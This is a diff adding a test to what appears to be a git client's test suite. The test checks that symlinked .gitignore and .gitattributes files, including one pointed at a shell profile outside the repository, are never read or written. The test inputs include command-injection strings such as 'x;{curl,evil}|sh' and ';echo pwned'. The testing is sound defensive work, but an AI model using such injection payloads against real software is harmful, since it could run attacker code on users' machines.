@@ -3255,6 +3255,31 @@ test('symlinks in a repository never let the app read or write files outside it 
   assert.equal(read(outside, 'secret.txt'), 'secret\n');
 });
 
+test('a symlinked .gitignore or .gitattributes (git ignores them, a clone still checks them out) is never read or written: Ignore, LFS track / untrack, LFS info', async () => {
+  const repo = path.join(tmp, 'linked-rules');
+  const outside = fs.mkdtempSync(path.join(tmp, 'outside-'));
+  await init(repo);
+  write(outside, '.zshrc', 'export A=1\n');
+  write(outside, 'attrs', '*.psd filter=lfs diff=lfs merge=lfs -text\n');
+  fs.symlinkSync(path.join(outside, '.zshrc'), path.join(repo, '.gitignore'));
+  fs.symlinkSync(path.join(outside, 'attrs'), path.join(repo, '.gitattributes'));
+
+  await assert.rejects(ops.ignore(repo, '/x;echo pwned'), /symbolic link/);
+  await assert.rejects(ops.ignore(repo, ['/a', '/b']), /symbolic link/);
+  await assert.rejects(ops.lfsTrack(repo, 'x;{curl,evil}|sh'), /symbolic link/);
+  await assert.rejects(ops.lfsUntrack(repo, '*.psd'), /symbolic link/);
+  assert.deepEqual((await ops.lfsInfo(repo)).patterns, []);
+  assert.equal(read(outside, '.zshrc'), 'export A=1\n');
+  assert.equal(read(outside, 'attrs'), '*.psd filter=lfs diff=lfs merge=lfs -text\n');
+
+  // a link to a file inside the repository is refused too: git wouldn't read it
+  fs.rmSync(path.join(repo, '.gitignore'));
+  write(repo, 'rules.txt', '');
+  fs.symlinkSync('rules.txt', path.join(repo, '.gitignore'));
+  await assert.rejects(ops.ignore(repo, '/x'), /symbolic link/);
+  assert.equal(read(repo, 'rules.txt'), '');
+});
+
 test('rejects option-injection names, path escapes, invalid branch names', async () => {
   const repo = path.join(tmp, 'validation');
   await init(repo);
